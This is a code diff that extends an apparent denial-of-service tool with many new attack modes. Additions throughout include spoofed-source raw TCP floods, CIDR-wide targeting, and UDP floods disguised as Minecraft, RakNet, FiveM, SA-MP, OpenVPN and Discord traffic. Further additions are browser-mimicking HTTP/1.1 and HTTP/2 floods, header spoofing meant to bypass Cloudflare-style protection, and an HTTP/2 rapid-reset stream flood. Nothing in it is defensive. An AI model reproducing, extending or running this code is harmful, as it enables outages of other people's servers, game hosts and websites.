@@ -49,6 +49,29 @@ TCP_OPTS = (
 
 FLAGS = {"syn": 0x02, "ack": 0x10, "rst": 0x04, "fin": 0x01, "psh": 0x18, "xmas": 0x29}
 
+# option-block variants for the OVH / BGP / Godly raw TCP floods
+TCP_OPTS_VARIANTS = (
+    TCP_OPTS,
+    b"\x02\x04\x05\xb4\x04\x02\x01\x01",
+    b"\x02\x04\x05\xb4\x01\x03\x03\x07\x01\x01\x08\x0a" + b"\x00" * 8,
+    b"",
+)
+
+
+def target_at(spec, rnd=random) -> str:
+    """Resolve a plain IP or pick one host from a CIDR target per call."""
+    if spec and "/" in spec:
+        try:
+            base, bits = spec.split("/", 1)
+            bits = int(bits)
+            ip = struct.unpack("!I", socket.inet_aton(base))[0]
+            mask = (0xFFFFFFFF << (32 - bits)) & 0xFFFFFFFF
+            host = rnd.getrandbits(32 - bits) if bits < 32 else 0
+            return socket.inet_ntoa(struct.pack("!I", (ip & mask) | host))
+        except Exception:
+            return spec
+    return spec
+
 
 def build_ip(src: str, dst: str, proto: int, payload: bytes,
              ident: int = None, ttl: int = 64, frag: int = 0x4000) -> bytes:
@@ -83,12 +106,16 @@ def build_tcp(sport: int, dport: int, seq: int, ack: int, flags: int,
     return struct.pack("!HHIIBBHHH", sport, dport, seq, ack, off << 4, flags, window, 0, 0) + options
 
 
-def tcp_packet(src: str, dst: str, dport: int, flags: int, payload: bytes = b"") -> bytes:
-    sport = random.randint(1024, 65535)
-    seg = build_tcp(sport, dport, random.getrandbits(32), random.getrandbits(32), flags) + payload
+def tcp_packet(src: str, dst: str, dport: int, flags: int, payload: bytes = b"",
+               ttl: int = 64, window: int = 64240, options: bytes = TCP_OPTS,
+               sport: int = None) -> bytes:
+    if sport is None:
+        sport = random.randint(1024, 65535)
+    seg = build_tcp(sport, dport, random.getrandbits(32), random.getrandbits(32), flags,
+                    window=window, options=options) + payload
     chk = _l4_csum(src, dst, 6, seg)
     seg = seg[:16] + struct.pack("!H", chk) + seg[18:]
-    return build_ip(src, dst, 6, seg)
+    return build_ip(src, dst, 6, seg, ttl=ttl)
 
 
 def build_udp(sport: int, dport: int, payload: bytes) -> bytes:
@@ -194,6 +221,175 @@ def amp_payload(kind: str, cfg: dict, rnd=random) -> bytes:
         return b"\x21"
     raise ValueError(kind)
 
+# ----------------------------------------------------------------------------- protocol payloads
+
+ALNUM = "abcdefghijklmnopqrstuvwxyz0123456789"
+RAKNET_MAGIC = bytes.fromhex("00ffff00fefefefefdfdfdfd12345678")
+RDP_X224_CR = bytes.fromhex("030000130ee000000000000100080003000000")
+
+SSH_BANNERS = (
+    "SSH-2.0-OpenSSH_9.6p1 Ubuntu-3ubuntu13.5",
+    "SSH-2.0-OpenSSH_8.9p1 Ubuntu-3ubuntu0.6",
+    "SSH-2.0-OpenSSH_7.4",
+    "SSH-2.0-OpenSSH_9.3 FreeBSD-20231003",
+    "SSH-2.0-PuTTY_0.81",
+    "SSH-2.0-libssh_0.10.6",
+    "SSH-2.0-Paramiko_3.4.0 Python_3.11",
+    "SSH-2.0-dropbear_2022.83",
+    "SSH-2.0-Cisco-1.25",
+    "SSH-2.0-RomSSH_1.0",
+)
+
+
+def parse_payload(text):
+    """--payload value: plain text, or hex:0011aabb. None/empty -> None."""
+    if text is None or text == "":
+        return None
+    if isinstance(text, bytes):
+        return text
+    if text.startswith("hex:"):
+        try:
+            return bytes.fromhex("".join(text[4:].split()))
+        except ValueError:
+            return None
+    return text.encode("utf-8", "ignore")
+
+
+def _varint(v: int) -> bytes:
+    out = bytearray()
+    while True:
+        b = v & 0x7F
+        v >>= 7
+        if v:
+            b |= 0x80
+        out.append(b)
+        if not v:
+            return bytes(out)
+
+
+def _mc_string(s: str) -> bytes:
+    b = s.encode("utf-8", "ignore")
+    return _varint(len(b)) + b
+
+
+def mc_handshake_payload(host, port, rnd=random, login=False) -> bytes:
+    """Minecraft Java handshake + status request (or login start) as one framed blob."""
+    state = 2 if login else 1
+    body = (_varint(0x00) + _varint(767) + _mc_string(str(host)) +
+            struct.pack("!H", int(port) & 0xFFFF) + _varint(state))
+    hs = _varint(len(body)) + body
+    if login:
+        name = "".join(rnd.choice(ALNUM) for _ in range(rnd.randint(3, 16)))
+        lb = _varint(0x00) + _mc_string(name)
+        return hs + _varint(len(lb)) + lb
+    return hs + b"\x01\x00"
+
+
+def openvpn_payload(rnd=random) -> bytes:
+    # P_CONTROL_HARD_RESET_CLIENT_V2 (opcode 7 -> 0x38), occasionally V1/V3
+    op = 0x38 if rnd.random() < 0.85 else rnd.choice((0x08, 0x50))
+    return bytes([op]) + os.urandom(8) + b"\x00\x00\x00\x00" + b"\x00"
+
+
+def samp_payload(ip, port, rnd=random) -> bytes:
+    base = ("%s:%d" % (ip, port)).encode("ascii", "ignore")
+    tail = bytes(rnd.choice(ALNUM.encode()) for _ in range(4))
+    return rnd.choice((
+        base + b"SAMP" + tail,
+        b"\x0c" + base + b"SAMP" + tail,
+        base + b"SAMP" + tail + b"\x00",
+        base + b"rcon" + os.urandom(4),
+    ))
+
+
+def source_query_payload(rnd=random) -> bytes:
+    return rnd.choice((
+        b"\xff\xff\xff\xffTSource Engine Query\x00",
+        b"\xff\xff\xff\xffTSource Engine Query\x00\xff\xff\xff\xff",
+        b"\xff\xff\xff\xffU\xff\xff\xff\xff",
+        b"\xff\xff\xff\xffV\xff\xff\xff\xff",
+        b"\xff\xff\xff\xffW\x00\x00\x00\x00",
+        b"\xff\xff\xff\xffgetinfo " + ("%08x" % rnd.getrandbits(32)).encode(),
+        b"\xff\xff\xff\xffgetstatus",
+    ))
+
+
+def raknet_payload(rnd=random) -> bytes:
+    tm = rnd.getrandbits(64).to_bytes(8, "big")
+    guid = rnd.getrandbits(64).to_bytes(8, "big")
+    v = rnd.randrange(4)
+    if v == 0:      # 4.x unconnected ping
+        return b"\x01" + tm + RAKNET_MAGIC + guid
+    if v == 1:      # pre-4.0 32-bit timestamp
+        return b"\x01" + tm[:4] + RAKNET_MAGIC + guid
+    if v == 2:      # 0x02 variant
+        return b"\x02" + tm + RAKNET_MAGIC + guid
+    # 4.08i extra trailing field
+    return b"\x01" + tm + RAKNET_MAGIC + guid + rnd.getrandbits(16).to_bytes(2, "big")
+
+
+def fivem_payload(rnd=random) -> bytes:
+    return rnd.choice((
+        b"\xff\xff\xff\xffgetinfo " + ("%08x" % rnd.getrandbits(32)).encode(),
+        b"\xff\xff\xff\xffgetstatus",
+        b"\xff\xff\xff\xffgetchallenge " + ("%08x" % rnd.getrandbits(32)).encode(),
+        b"\xff\xff\xff\xffTSource Engine Query\x00",
+        b"CitizenFX" + rnd.getrandbits(32).to_bytes(4, "big") + os.urandom(rnd.randint(4, 32)),
+    ))
+
+
+def game_payload(ip, port, rnd=random) -> bytes:
+    if rnd.random() < 0.45:
+        return rnd.choice((source_query_payload(rnd), raknet_payload(rnd),
+                           samp_payload(ip, port, rnd), fivem_payload(rnd),
+                           b"\xff\xff\xff\xffgetstatus\x0a"))
+    return os.urandom(rnd.randint(16, 96))
+
+
+def discord_payload(rnd=random) -> bytes:
+    if rnd.random() < 0.5:
+        # STUN binding request, 20-byte header + attribute
+        attr = bytes.fromhex("00060024") + os.urandom(36)
+        return (struct.pack("!HH", 0x0001, len(attr)) + b"\x21\x12\xa4\x42" +
+                os.urandom(12) + attr)
+    # RTP-shaped media datagram with rotating seq/timestamp/SSRC
+    hdr = (b"\x80\x78" + rnd.getrandbits(16).to_bytes(2, "big") +
+           rnd.getrandbits(32).to_bytes(4, "big") + rnd.getrandbits(32).to_bytes(4, "big"))
+    return hdr + os.urandom(rnd.randint(160, 900))
+
+
+def ssh_banner(rnd=random) -> bytes:
+    return (rnd.choice(SSH_BANNERS) + "\r\n").encode()
+
+
+def rdp_payload(rnd=random) -> bytes:
+    if rnd.random() < 0.5:
+        return RDP_X224_CR
+    cookie = "Cookie: mstshash=%s\r\n" % "".join(rnd.choice(ALNUM) for _ in range(8))
+    x = b"\xe0\x00\x00\x00\x00\x00" + cookie.encode() + b"\x01\x00\x08\x00\x03\x00\x00\x00"
+    x224 = bytes([len(x)]) + x
+    return b"\x03\x00" + struct.pack("!H", 4 + len(x224)) + x224
+
+
+def _fake_tls_hello(rnd=random) -> bytes:
+    ciphers = os.urandom(rnd.randint(8, 24))
+    body = (b"\x03\x03" + os.urandom(32) + b"\x00" + struct.pack("!H", len(ciphers)) +
+            ciphers + b"\x01\x00" + b"\x00\x00\x00\x00")
+    return b"\x16\x03\x01" + struct.pack("!H", len(body)) + body
+
+
+def socket_payload(rnd=random) -> bytes:
+    return rnd.choice((
+        _fake_tls_hello(rnd),
+        ("GET /%s HTTP/1.1\r\nHost: %s\r\nUser-Agent: %s\r\n\r\n"
+         % ("".join(rnd.choice(ALNUM) for _ in range(8)), rand_ip(rnd),
+            rnd.choice(USER_AGENTS))).encode(),
+        ssh_banner(rnd),
+        RDP_X224_CR,
+        b"\xff\xff\xff\xff" + os.urandom(rnd.randint(16, 64)),
+        os.urandom(rnd.randint(64, 256)),
+    ))
+
 # ----------------------------------------------------------------------------- spoofing
 
 def spoof_src(cfg, rnd=random) -> str:
@@ -271,7 +467,7 @@ def l4_worker(cfg, sent, err, pause):
             s = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
             s.settimeout(0.4)
             try:
-                s.connect((dst, dport))
+                s.connect((target_at(dst, rnd), dport))
             finally:
                 s.close()
         _spin(one, sent, err, pause)
@@ -280,15 +476,83 @@ def l4_worker(cfg, sent, err, pause):
         sock = socket.socket(socket.AF_INET, socket.SOCK_DGRAM)
         sock.setsockopt(socket.SOL_SOCKET, socket.SO_SNDBUF, 1 << 22)
         body = os.urandom(cfg.get("size") or 1200)
-        _spin(lambda: sock.sendto(body, (dst, dport)), sent, err, pause)
+        _spin(lambda: sock.sendto(body, (target_at(dst, rnd), dport)), sent, err, pause)
 
     elif method == "udprand":
         sock = socket.socket(socket.AF_INET, socket.SOCK_DGRAM)
         sock.setsockopt(socket.SOL_SOCKET, socket.SO_SNDBUF, 1 << 22)
         bodies = [os.urandom(rnd.randint(64, 1400)) for _ in range(16)]
         def one():
-            sock.sendto(bodies[rnd.randrange(16)], (dst, rnd.randint(1, 65535)))
+            sock.sendto(bodies[rnd.randrange(16)], (target_at(dst, rnd), rnd.randint(1, 65535)))
         _spin(one, sent, err, pause)
+
+    elif method == "tcp-moje":
+        status = mc_handshake_payload(cfg.get("host_header") or dst, dport, rnd, login=False)
+        login = mc_handshake_payload(cfg.get("host_header") or dst, dport, rnd, login=True)
+        payloads = (status, status, login)
+        def one():
+            s = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
+            s.settimeout(0.4)
+            try:
+                s.connect((target_at(dst, rnd), dport))
+                s.sendall(rnd.choice(payloads))
+                try:
+                    s.recv(512)
+                except OSError:
+                    pass
+            finally:
+                s.close()
+        _spin(one, sent, err, pause)
+
+    elif method in ("homehold", "openvpn", "udpcustom", "samp", "gmod",
+                    "udpbypass", "udpbig", "raknet", "game", "fivem",
+                    "udp-gbps", "udp-pps"):
+        sock = socket.socket(socket.AF_INET, socket.SOCK_DGRAM)
+        sock.setsockopt(socket.SOL_SOCKET, socket.SO_SNDBUF, 1 << 22)
+        if method == "udpcustom":
+            body = parse_payload(cfg.get("payload")) or os.urandom(1024)
+            _spin(lambda: sock.sendto(body, (target_at(dst, rnd), dport)), sent, err, pause)
+        elif method == "udpbig":
+            size = max(64, min(65507, cfg.get("size") or 1400))
+            body = os.urandom(size)
+            _spin(lambda: sock.sendto(body, (target_at(dst, rnd), dport)), sent, err, pause)
+        elif method == "udp-gbps":
+            size = max(64, min(65507, cfg.get("size") or 1472))
+            bodies = [os.urandom(size) for _ in range(4)]
+            _spin(lambda: sock.sendto(bodies[rnd.randrange(4)], (target_at(dst, rnd), dport)),
+                  sent, err, pause)
+        elif method == "udp-pps":
+            bodies = [os.urandom(rnd.randint(8, 64)) for _ in range(32)]
+            def one():
+                sock.sendto(bodies[rnd.randrange(32)], (target_at(dst, rnd), rnd.randint(1, 65535)))
+            _spin(one, sent, err, pause)
+        elif method == "udpbypass":
+            bodies = [os.urandom(rnd.randint(32, 256)) for _ in range(32)]
+            _spin(lambda: sock.sendto(bodies[rnd.randrange(32)], (target_at(dst, rnd), dport)),
+                  sent, err, pause)
+        elif method == "homehold":
+            bodies = [os.urandom(rnd.randint(64, 1024)) for _ in range(16)]
+            _spin(lambda: sock.sendto(bodies[rnd.randrange(16)], (target_at(dst, rnd), dport)),
+                  sent, err, pause)
+        elif method == "openvpn":
+            bodies = [openvpn_payload(rnd) for _ in range(64)]
+            _spin(lambda: sock.sendto(bodies[rnd.randrange(64)], (target_at(dst, rnd), dport)),
+                  sent, err, pause)
+        elif method == "samp":
+            _spin(lambda: sock.sendto(samp_payload(dst, dport, rnd), (target_at(dst, rnd), dport)),
+                  sent, err, pause)
+        elif method == "gmod":
+            _spin(lambda: sock.sendto(source_query_payload(rnd), (target_at(dst, rnd), dport)),
+                  sent, err, pause)
+        elif method == "raknet":
+            _spin(lambda: sock.sendto(raknet_payload(rnd), (target_at(dst, rnd), dport)),
+                  sent, err, pause)
+        elif method == "fivem":
+            _spin(lambda: sock.sendto(fivem_payload(rnd), (target_at(dst, rnd), dport)),
+                  sent, err, pause)
+        else:  # game
+            _spin(lambda: sock.sendto(game_payload(dst, dport, rnd), (target_at(dst, rnd), dport)),
+                  sent, err, pause)
 
     elif method == "icmp":
         sock = _raw()
@@ -305,6 +569,56 @@ def l4_worker(cfg, sent, err, pause):
             for pkt in ip_fragments(src, dst, 17, udp):
                 sock.sendto(pkt, (dst, 0))
         _spin(one, sent, err, pause, batch=32)
+
+    elif method == "discord":
+        sock = _raw()
+        pools = [discord_payload(rnd) for _ in range(32)]
+        def one():
+            dip = target_at(dst, rnd)
+            src = spoof_src(cfg, rnd)
+            udp = build_udp(rnd.randint(1024, 65535), dport, pools[rnd.randrange(32)])
+            sock.sendto(build_ip(src, dip, 17, udp), (dip, 0))
+        _spin(one, sent, err, pause)
+
+    elif method in ("tcpboom", "ovh", "socket", "tcp-godly", "tcprdp", "ssh",
+                    "tcpbypass", "mcje"):
+        sock = _raw()
+        def one():
+            dip = target_at(dst, rnd)
+            src = spoof_src(cfg, rnd)
+            ttl = 64
+            opts = TCP_OPTS
+            if method == "tcpboom":
+                flags = rnd.choice((0x02, 0x10, 0x18))
+                payload = b"" if flags == 0x02 else os.urandom(rnd.randint(0, 64))
+                ttl = rnd.choice((54, 64, 128))
+                opts = rnd.choice(TCP_OPTS_VARIANTS)
+            elif method == "ovh":
+                flags = rnd.choice((0x02, 0x10, 0x18, 0x04))
+                payload = os.urandom(rnd.randint(0, 128))
+                ttl = rnd.randint(40, 128)
+                opts = rnd.choice(TCP_OPTS_VARIANTS)
+            elif method == "socket":
+                flags = 0x18
+                payload = socket_payload(rnd)
+            elif method == "tcp-godly":
+                flags = 0x18
+                payload = os.urandom(rnd.randint(64, 512))
+                opts = rnd.choice(TCP_OPTS_VARIANTS)
+            elif method == "tcprdp":
+                flags = 0x18
+                payload = rdp_payload(rnd)
+            elif method == "ssh":
+                flags = 0x18
+                payload = ssh_banner(rnd)
+            elif method == "tcpbypass":
+                flags = rnd.choice((0x10, 0x18))
+                payload = os.urandom(rnd.randint(0, 96))
+            else:  # mcje
+                flags = 0x18
+                payload = mc_handshake_payload(dst, dport, rnd, login=rnd.random() < 0.4)
+            sock.sendto(tcp_packet(src, dip, dport, flags, payload, ttl=ttl, options=opts), (dip, 0))
+        _spin(one, sent, err, pause, batch=64)
 
     elif method.startswith("amp:"):
         kind = method.split(":", 1)[1]
@@ -331,10 +645,16 @@ def l4_worker(cfg, sent, err, pause):
         raise SystemExit("unknown l4 method " + method)
 
 
+L4_SOCKET_METHODS = {"tcp", "udp", "udprand", "tcp-moje", "homehold", "openvpn",
+                     "udpcustom", "samp", "gmod", "udpbypass", "udpbig", "raknet",
+                     "game", "fivem", "udp-gbps", "udp-pps"}
+L4_RAW_PAYLOAD_METHODS = {"tcpboom", "ovh", "socket", "tcp-godly", "tcprdp",
+                          "ssh", "tcpbypass", "mcje", "discord"}
+RAW_METHODS = {"syn", "ack", "rst", "fin", "psh", "xmas", "icmp", "frag"} | L4_RAW_PAYLOAD_METHODS
+
+
 def check_platform(method):
-    if method.startswith("amp:"):
-        method = "amp"
-    if method in ("syn", "ack", "rst", "fin", "psh", "xmas", "icmp", "frag", "amp"):
+    if method.startswith("amp:") or method in RAW_METHODS:
         if IS_WIN:
             return ("Windows raw sockets block TCP data and non-local-source UDP "
                     "(MS KB 884487). Run this mode on Linux/WSL2 as root.")
@@ -398,7 +718,33 @@ ACCEPTS = ["text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,ima
            "application/json, text/plain, */*", "*/*"]
 LANGS = ["en-US,en;q=0.9", "en-GB,en;q=0.8", "de-DE,de;q=0.9,en;q=0.7", "fr-FR,fr;q=0.9,en;q=0.6"]
 VERBS = ["GET", "POST", "HEAD", "PUT", "DELETE", "OPTIONS", "PATCH"]
-ALNUM = "abcdefghijklmnopqrstuvwxyz0123456789"
+
+CHROME_UAS = [
+    "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36",
+    "Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36",
+    "Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/130.0.0.0 Safari/537.36",
+    "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36 Edg/131.0.0.0",
+]
+FIREFOX_UAS = [
+    "Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:133.0) Gecko/20100101 Firefox/133.0",
+    "Mozilla/5.0 (X11; Linux x86_64; rv:133.0) Gecko/20100101 Firefox/133.0",
+    "Mozilla/5.0 (Macintosh; Intel Mac OS X 10.15; rv:133.0) Gecko/20100101 Firefox/133.0",
+]
+SEC_CH_UA = [
+    '"Chromium";v="131", "Not_A Brand";v="24", "Google Chrome";v="131"',
+    '"Google Chrome";v="131", "Chromium";v="131", "Not_A Brand";v="24"',
+    '"Chromium";v="130", "Google Chrome";v="130", "Not?A_Brand";v="99"',
+]
+REFERERS = [
+    "https://www.google.com/", "https://www.bing.com/", "https://duckduckgo.com/",
+    "https://www.reddit.com/", "https://t.co/", "https://www.facebook.com/",
+    "https://news.ycombinator.com/", "https://github.com/", "https://www.youtube.com/",
+]
+PROFILE_METHODS = {"http-cf", "http-emulate", "http-raw", "tls", "browser", "httpsbypass"}
+H2_METHODS = {"h2rapid"} | PROFILE_METHODS
+FIREFOX_CIPHERS = ("ECDHE-ECDSA-AES128-GCM-SHA256:ECDHE-RSA-AES128-GCM-SHA256:"
+                   "ECDHE-ECDSA-CHACHA20-POLY1305:ECDHE-RSA-CHACHA20-POLY1305:"
+                   "ECDHE-ECDSA-AES256-GCM-SHA384:ECDHE-RSA-AES256-GCM-SHA384")
 
 
 def rand_ip(rnd=random):
@@ -411,6 +757,178 @@ def rand_ip(rnd=random):
 
 def _word(rnd, lo=4, hi=10):
     return "".join(rnd.choice(ALNUM) for _ in range(rnd.randint(lo, hi)))
+
+
+def _cookie_header(jar):
+    return "; ".join("%s=%s" % (k, v) for k, v in jar.items())
+
+
+def _profile_path(cfg, rnd):
+    path = cfg.get("path") or "/"
+    return path + ("&" if "?" in path else "?") + "_=%08x" % rnd.getrandbits(32)
+
+
+def _profile_name(m):
+    if m == "http-emulate":
+        return "firefox"
+    if m == "http-raw":
+        return "raw"
+    return "chrome"
+
+
+def build_profile_request(cfg, rnd=random, profile="chrome", jar=None) -> bytes:
+    """Full browser-profile HTTP/1.1 request: Chrome / Firefox / raw shuffled."""
+    jar = jar if jar is not None else {}
+    path = _profile_path(cfg, rnd)
+    method = "GET"
+    if profile == "raw" and rnd.random() < 0.25:
+        method = rnd.choice(("GET", "POST", "HEAD"))
+    body = b""
+    hdrs = []
+    if profile == "firefox":
+        hdrs += [
+            ("Host", cfg["host_header"]),
+            ("User-Agent", rnd.choice(FIREFOX_UAS)),
+            ("Accept", "text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8"),
+            ("Accept-Language", rnd.choice(LANGS)),
+            ("Accept-Encoding", "gzip, deflate, br"),
+            ("DNT", "1"),
+            ("Upgrade-Insecure-Requests", "1"),
+            ("Sec-Fetch-Dest", "document"),
+            ("Sec-Fetch-Mode", "navigate"),
+            ("Sec-Fetch-Site", rnd.choice(("none", "same-origin", "cross-site"))),
+            ("Sec-Fetch-User", "?1"),
+            ("Referer", rnd.choice(REFERERS)),
+            ("Connection", "keep-alive"),
+        ]
+    else:
+        hdrs += [
+            ("Host", cfg["host_header"]),
+            ("Connection", "keep-alive"),
+            ("sec-ch-ua", rnd.choice(SEC_CH_UA)),
+            ("sec-ch-ua-mobile", "?0"),
+            ("sec-ch-ua-platform", rnd.choice(('"Windows"', '"macOS"', '"Linux"'))),
+            ("Upgrade-Insecure-Requests", "1"),
+            ("User-Agent", rnd.choice(CHROME_UAS if profile != "raw" else USER_AGENTS)),
+            ("Accept", "text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,image/apng,*/*;q=0.8,application/signed-exchange;v=b3;q=0.7"),
+            ("Sec-Fetch-Site", rnd.choice(("none", "same-origin", "cross-site"))),
+            ("Sec-Fetch-Mode", "navigate"),
+            ("Sec-Fetch-User", "?1"),
+            ("Sec-Fetch-Dest", "document"),
+            ("Referer", rnd.choice(REFERERS)),
+            ("Accept-Encoding", "gzip, deflate, br, zstd"),
+            ("Accept-Language", rnd.choice(LANGS)),
+        ]
+    if jar:
+        hdrs.append(("Cookie", _cookie_header(jar)))
+    if cfg.get("method") == "httpsbypass":
+        hdrs += [
+            ("X-Forwarded-For", rand_ip(rnd)),
+            ("X-Real-IP", rand_ip(rnd)),
+            ("CF-Connecting-IP", rand_ip(rnd)),
+            ("True-Client-IP", rand_ip(rnd)),
+            ("X-Forwarded-Proto", "https"),
+            ("Cache-Control", rnd.choice(("no-cache", "max-age=0", "no-store"))),
+        ]
+    if profile == "raw" or cfg.get("method") == "httpsbypass":
+        rnd.shuffle(hdrs)
+    if method == "POST":
+        body = os.urandom(rnd.randint(32, 512))
+        hdrs += [("Content-Type", "application/x-www-form-urlencoded"),
+                 ("Content-Length", str(len(body)))]
+    head = ("%s %s HTTP/1.1\r\n" % (method, path)) + "".join("%s: %s\r\n" % kv for kv in hdrs) + "\r\n"
+    return head.encode() + body
+
+
+def build_h2_headers(cfg, rnd=random, profile="chrome", jar=None):
+    """Header list for an HTTP/2 HEADERS frame (lowercase names, pseudo first)."""
+    jar = jar if jar is not None else {}
+    path = _profile_path(cfg, rnd)
+    scheme = "https" if cfg.get("tls") else "http"
+    hs = [
+        (":method", "GET"),
+        (":authority", cfg["host_header"]),
+        (":scheme", scheme),
+        (":path", path),
+    ]
+    if profile == "firefox":
+        hs += [
+            ("user-agent", rnd.choice(FIREFOX_UAS)),
+            ("accept", "text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8"),
+            ("accept-language", rnd.choice(LANGS)),
+            ("accept-encoding", "gzip, deflate, br"),
+            ("dnt", "1"),
+            ("upgrade-insecure-requests", "1"),
+            ("sec-fetch-dest", "document"),
+            ("sec-fetch-mode", "navigate"),
+            ("sec-fetch-site", rnd.choice(("none", "same-origin", "cross-site"))),
+            ("sec-fetch-user", "?1"),
+            ("referer", rnd.choice(REFERERS)),
+        ]
+    else:
+        hs += [
+            ("sec-ch-ua", rnd.choice(SEC_CH_UA)),
+            ("sec-ch-ua-mobile", "?0"),
+            ("sec-ch-ua-platform", rnd.choice(('"Windows"', '"macOS"', '"Linux"'))),
+            ("upgrade-insecure-requests", "1"),
+            ("user-agent", rnd.choice(CHROME_UAS)),
+            ("accept", "text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,*/*;q=0.8"),
+            ("sec-fetch-site", rnd.choice(("none", "same-origin", "cross-site"))),
+            ("sec-fetch-mode", "navigate"),
+            ("sec-fetch-user", "?1"),
+            ("sec-fetch-dest", "document"),
+            ("referer", rnd.choice(REFERERS)),
+            ("accept-encoding", "gzip, deflate, br"),
+            ("accept-language", rnd.choice(LANGS)),
+        ]
+    if cfg.get("method") == "httpsbypass":
+        hs += [("x-forwarded-for", rand_ip(rnd)), ("cf-connecting-ip", rand_ip(rnd)),
+               ("x-real-ip", rand_ip(rnd)), ("true-client-ip", rand_ip(rnd))]
+    if jar:
+        hs.append(("cookie", _cookie_header(jar)))
+    return hs
+
+
+def _harvest_cookies(data: bytes, jar: dict):
+    for line in data.split(b"\r\n"):
+        if line[:11].lower() == b"set-cookie:":
+            kv = line.split(b":", 1)[1].strip().split(b";", 1)[0]
+            if b"=" in kv:
+                k, v = kv.split(b"=", 1)
+                try:
+                    jar[k.decode("latin1").strip()] = v.decode("latin1").strip()
+                except Exception:
+                    pass
+
+
+def _harvest_h2_cookies(hdrs, jar: dict):
+    for k, v in hdrs or ():
+        try:
+            ks = k.decode("latin1") if isinstance(k, bytes) else str(k)
+            vs = v.decode("latin1") if isinstance(v, bytes) else str(v)
+        except Exception:
+            continue
+        if ks.lower() == "set-cookie":
+            kv = vs.split(";", 1)[0]
+            if "=" in kv:
+                name, val = kv.split("=", 1)
+                jar[name.strip()] = val.strip()
+
+
+def _alpn(writer):
+    try:
+        obj = writer.get_extra_info("ssl_object")
+        return obj.selected_alpn_protocol() if obj is not None else None
+    except Exception:
+        return None
+
+
+def _have_h2():
+    try:
+        import h2.connection  # noqa: F401
+        return True
+    except ImportError:
+        return False
 
 
 def build_request(cfg, rnd=random) -> bytes:
@@ -468,12 +986,14 @@ def make_ssl(cfg):
     ctx = ssl.SSLContext(ssl.PROTOCOL_TLS_CLIENT)
     ctx.check_hostname = False
     ctx.verify_mode = ssl.CERT_NONE
+    ciphers = (FIREFOX_CIPHERS if cfg["method"] == "http-emulate" else
+               "ECDHE+AESGCM:ECDHE+CHACHA20:DHE+AESGCM:!aNULL:!MD5:!DSS")
     try:
-        ctx.set_ciphers("ECDHE+AESGCM:ECDHE+CHACHA20:DHE+AESGCM:!aNULL:!MD5:!DSS")
+        ctx.set_ciphers(ciphers)
     except ssl.SSLError:
         pass
     try:
-        ctx.set_alpn_protocols(["h2", "http/1.1"] if cfg["method"] == "h2rapid" else ["http/1.1"])
+        ctx.set_alpn_protocols(["h2", "http/1.1"] if cfg["method"] in H2_METHODS else ["http/1.1"])
     except NotImplementedError:
         pass
     return ctx
@@ -539,6 +1059,53 @@ async def _h2_rapid(reader, writer, cfg, stats, rnd):
             break
 
 
+async def _h2_profile(reader, writer, cfg, stats, rnd, profile, jar):
+    """HTTP/2 request stream flood with browser headers + persisted cookies."""
+    try:
+        import h2.config
+        import h2.connection
+    except ImportError:
+        return False
+    try:
+        conn = h2.connection.H2Connection(
+            config=h2.config.H2Configuration(client_side=True, header_encoding="utf-8"))
+        conn.initiate_connection()
+        writer.write(conn.data_to_send())
+        await asyncio.wait_for(writer.drain(), timeout=cfg["timeout"])
+    except Exception:
+        return False
+    sid = 1
+    limit = cfg.get("streams") or 200
+    rapid = cfg.get("method") == "http-cf"
+    for n in range(limit):
+        try:
+            conn.send_headers(sid, build_h2_headers(cfg, rnd, profile, jar), end_stream=True)
+            writer.write(conn.data_to_send())
+            await asyncio.wait_for(writer.drain(), timeout=cfg["timeout"])
+            stats["sent"] += 1
+            if rapid:
+                conn.reset_stream(sid)
+                writer.write(conn.data_to_send())
+                await asyncio.wait_for(writer.drain(), timeout=cfg["timeout"])
+            if n % 8 == 0:
+                try:
+                    data = await asyncio.wait_for(reader.read(16384), timeout=0.02)
+                    if data:
+                        conn.receive_data(data)
+                        for ev in conn.events():
+                            hdrs = getattr(ev, "headers", None)
+                            if hdrs:
+                                _harvest_h2_cookies(hdrs, jar)
+                except asyncio.TimeoutError:
+                    pass
+                except Exception:
+                    pass
+            sid += 2
+        except Exception:
+            break
+    return True
+
+
 class L7Engine:
     def __init__(self, cfg):
         self.cfg = cfg
@@ -547,6 +1114,7 @@ class L7Engine:
         self._paused = False
         self._thread = None
         self.t0 = None
+        self._cookies = {}
 
     # -- lifecycle ---------------------------------------------------------
     def start(self):
@@ -619,7 +1187,7 @@ class L7Engine:
                 self.stats["conns"] += 1
                 m = cfg["method"]
 
-                if m == "tls":
+                if m == "tlshand":
                     self.stats["sent"] += 1
                 elif m == "slow":
                     self.stats["sent"] += 1
@@ -637,6 +1205,32 @@ class L7Engine:
                         self.stats["held"] -= 1
                 elif m == "h2rapid":
                     await _h2_rapid(reader, writer, cfg, self.stats, rnd)
+                elif m in PROFILE_METHODS:
+                    jar = self._cookies.setdefault(idx, {})
+                    if not jar:
+                        jar["_ga"] = "GA1.2.%d.%d" % (rnd.getrandbits(31), int(time.time()))
+                    profile = _profile_name(m)
+                    if m == "http-raw":
+                        profile = rnd.choice(("chrome", "firefox"))
+                    if cfg["tls"] and _alpn(writer) == "h2" and _have_h2():
+                        ok = await _h2_profile(reader, writer, cfg, self.stats, rnd, profile, jar)
+                        if not ok:
+                            self.stats["err"] += 1
+                    else:
+                        for n in range(cfg["pipeline"]):
+                            writer.write(build_profile_request(cfg, rnd, profile, jar))
+                            await asyncio.wait_for(writer.drain(), timeout=cfg["timeout"])
+                            self.stats["sent"] += 1
+                            want = cfg["read"] or (n == 0 and m in ("browser", "http-emulate", "http-cf", "tls"))
+                            if want:
+                                try:
+                                    data = await asyncio.wait_for(
+                                        reader.read(cfg["read"] or 8192),
